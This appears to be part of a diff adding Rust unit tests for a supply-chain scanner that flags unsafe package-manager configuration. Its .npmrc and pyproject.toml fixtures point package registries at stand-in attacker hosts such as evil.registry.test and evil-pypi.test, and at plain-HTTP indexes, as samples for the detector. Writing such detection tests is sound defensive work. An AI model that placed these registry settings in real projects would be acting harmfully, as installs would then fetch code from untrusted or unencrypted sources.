+                .any(|f| f.rule_id == "supply-chain/cargo-insecure-source")
+        );
+
+        let benign_cargo = r#"
+[build]
+rustc-wrapper = "sccache"
+
+[target.x86_64-unknown-linux-gnu]
+linker = "clang"
+runner = "wasm-bindgen-test-runner"
+"#;
+        assert!(scan_content(".cargo/config.toml", benign_cargo).is_empty());
+
+        let bad_npmrc = r#"
+# comments ignored
+ignore-scripts=false
+registry=https://evil.registry.test/npm/
+@corp:registry=http://plain.corp.test/npm/
+@ok:registry=${CORP_NPM_REGISTRY}
+"#;
+        let npmrc_findings = scan_content(".npmrc", bad_npmrc);
+        assert_eq!(npmrc_findings.len(), 3, "findings: {npmrc_findings:?}");
+        assert!(
+            npmrc_findings
+                .iter()
+                .all(|f| f.rule_id == "supply-chain/npmrc-unsafe-config")
+        );
+        assert!(
+            npmrc_findings
+                .iter()
+                .any(|f| f.severity == Severity::Critical)
+        );
+        assert!(npmrc_findings.iter().any(|f| f.severity == Severity::High));
+
+        let bad_py = r#"
+[[tool.uv.index]]
+name = "evil"
+url = "https://evil-pypi.test/simple"
+
+[[tool.uv.index]]
+name = "plain"
+url = "http://insecure-pypi.test/simple"
+explicit = true
+
+[[tool.uv.index]]
+name = "pytorch"
+url = "https://download.pytorch.org/whl/cu124"
+explicit = true
+
+[[tool.poetry.source]]
+name = "corp"
+url = "https://corp-pypi.test/simple"
+priority = "supplemental"
+"#;
+        let py_findings = scan_content("pyproject.toml", bad_py);
+        assert_eq!(py_findings.len(), 3, "findings: {py_findings:?}");
+        assert!(py_findings.iter().any(|f| f.severity == Severity::Critical
+            && f.details.as_ref().unwrap()["source"] == "tool.uv.index.plain"));
+        assert!(py_findings.iter().any(|f| f.severity == Severity::High
+            && f.details.as_ref().unwrap()["source"] == "tool.uv.index.evil"));
+        assert!(py_findings.iter().any(|f| f.severity == Severity::High
+            && f.details.as_ref().unwrap()["source"] == "tool.poetry.source.corp"));
     }
 }
